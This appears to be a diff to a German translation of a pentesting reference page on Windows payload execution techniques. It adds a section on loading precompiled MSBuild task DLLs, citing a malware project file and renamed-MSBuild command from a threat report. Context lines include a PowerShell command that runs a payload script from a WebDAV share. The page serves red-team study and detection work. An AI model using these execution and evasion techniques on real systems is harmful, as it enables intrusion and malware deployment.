@@ -112,8 +112,8 @@ Payload auf der Festplatte gespeichert: **NEIN** (_zumindest konnte ich mit Proc
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
-Prozess, der den Netzwerkaufruf ausführt: **svchost.exe**\
-Payload auf der Festplatte gespeichert: **lokaler WebDAV-Client-Cache**.<sup>[[5]](#references)</sup>
+Prozess mit Netzwerkaufruf: **svchost.exe**\
+Auf die Festplatte geschriebene Nutzlast: **lokaler Cache des WebDAV-Clients**.<sup>[[5]](#references)</sup>
 
 **Einzeiler:**
 
@@ -422,6 +422,32 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 
 Ein bösartiges C#-Projekt kann auch ein [MSBuild-Entwurfszeitziel ausführen, wenn es in Visual Studio geöffnet wird](../../desktop-application-security/visual-studio-project-msbuild-execution.md), bevor jemand ausdrücklich `MSBuild.exe` aufruft oder das Projekt erstellt.<sup>[[28]](#references)</sup>
 
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>Vorkompilierte .NET-Aufgaben
+
+Statt Inline-C# in das Projekt einzubetten, registrieren Sie eine **vorkompilierte Aufgaben-DLL** mit `UsingTask`.<sup>[[29]](#references)</sup> Die referenzierte Klasse muss `Microsoft.Build.Framework.ITask` implementieren, üblicherweise durch Ableiten von `Microsoft.Build.Utilities.Task` und Überschreiben von `Execute()`. Eine beliebige .NET-DLL reicht nicht aus.<sup>[[30]](#references)</sup>
+
+Netskope dokumentierte die folgende Projektdatei (`NovosUpdater.csproj`) zusammen mit einer umbenannten, von Microsoft signierten MSBuild-Executable für .NET Framework (`NovosUpdater.exe`) und ihrer Aufgaben-DLL in einem benutzerbeschreibbaren Verzeichnis. Das Ziel ruft die DLL-gestützte Aufgabe ohne einen Inline-`CodeTaskFactory`-Block auf.<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+Der dokumentierte Aufruf verwendet die umbenannte MSBuild-Executable:<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**Assemblyladen:** Ein relativer `AssemblyFile`-Pfad wird relativ zum Verzeichnis der Projekt- oder Targets-Datei aufgelöst, in der `UsingTask` deklariert ist, **nicht relativ zum aktuellen Shell-Verzeichnis**. Die Registrierung allein lädt die Assembly nicht. MSBuild lädt sie, wenn die Aufgabe zum ersten Mal verwendet wird.<sup>[[29]](#references)</sup>
+
+**Laufzeit und Architektur:** `Runtime="CLR4"` erfordert MSBuild für .NET Framework. Die .NET-Version von MSBuild, die von `dotnet build` verwendet wird, kann keine `CLR4`-Aufgaben ausführen. Wenn die laufende Engine die angeforderte Laufzeit oder Architektur nicht erfüllt, kann MSBuild einen separaten Task-Host-Prozess verwenden, statt die Aufgabe im Prozess auszuführen.<sup>[[29]](#references)</sup>
+
 ## **CSC**
 
 C#-Code auf dem Computer des Opfers kompilieren.<sup>[[17]](#references)[[18]](#references)</sup>
@@ -585,5 +611,8 @@ WinPWN](https://github.com/SecureThisShit/WinPwn) PS-Konsole mit einigen offensi
 - [26] [Empire-Wiki](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Empire-Wiki](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 – Blinder-Tunnel-Kampagne zielt auf irakische Infrastruktur](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn – UsingTask-Element (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn – Aufgaben für MSBuild schreiben](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs – Einblick in PavinLoaders neue Angriffskette](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
